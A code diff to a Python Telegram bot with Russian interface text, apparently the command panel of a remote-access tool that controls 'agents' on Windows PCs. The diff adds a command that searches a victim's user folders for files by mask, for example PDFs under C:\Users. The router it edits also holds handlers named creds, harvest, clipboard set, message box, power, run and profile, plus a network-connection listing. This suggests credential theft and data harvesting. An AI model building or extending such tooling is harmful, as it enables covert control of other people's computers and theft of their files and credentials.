@@ -237,6 +237,8 @@ class Bot:
                 f"{p.get('pid')}  {p.get('name', '')}  {short(p.get('title') or '', 50)}"
                 for p in parsed
             )
+        if isinstance(parsed, list) and parsed and isinstance(parsed[0], dict) and "path" in parsed[0]:
+            return "\n".join(f"{f.get('size')}  {f.get('path')}" for f in parsed)
         if isinstance(parsed, list) and parsed and isinstance(parsed[0], dict) and "laddr" in parsed[0]:
             # соединения
             return "\n".join(
@@ -599,6 +601,27 @@ class Bot:
         await cq.answer()
         await self.run_task(cq.message, self._cid(cq), "profile", label="🧭 профиль")
 
+    async def cb_find(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        if await self.agent_or_alert(cq) is None:
+            return
+        ACTIVE["mode"] = "find"
+        await self.say(cq, "🔎 Каталог и маска: <code>C:\Users\* *.pdf</code>")
+
+    async def on_find(self, msg: Message) -> None:
+        if msg.text is None:
+            return
+        agent_id = ACTIVE["agent"]
+        if not agent_id:
+            await msg.answer("Открой ПК: /menu")
+            return
+        ACTIVE["mode"] = None
+        parts = msg.text.rsplit(" ", 1)
+        if len(parts) != 2:
+            await msg.answer("нужно: <каталог> <маска>")
+            return
+        await self.run_task(msg, agent_id, "find", {"dir": parts[0], "mask": parts[1].lower()}, label=f"🔎 {parts[1]}")
+
     async def cb_power(self, cq: CallbackQuery) -> None:
         await cq.answer()
         if await self.agent_or_alert(cq) is None:
@@ -820,6 +843,8 @@ class Bot:
             await self.on_clipset(msg)
         elif mode == "power":
             await self.on_power(msg)
+        elif mode == "find":
+            await self.on_find(msg)
         elif mode == "run":
             await self.on_run(msg)
         else:
@@ -966,6 +991,7 @@ def build_router(bot: Bot) -> Router:
     r.callback_query(F.data.startswith("msgbox:"))(bot.cb_msgbox)
     r.callback_query(F.data.startswith("clipset:"))(bot.cb_clipset)
     r.callback_query(F.data.startswith("power:"))(bot.cb_power)
+    r.callback_query(F.data.startswith("find:"))(bot.cb_find)
     r.callback_query(F.data.startswith("profile:"))(bot.cb_profile)
     r.callback_query(F.data.startswith("creds:"))(bot.cb_creds)
     r.callback_query(F.data.startswith("harvest:"))(bot.cb_harvest)
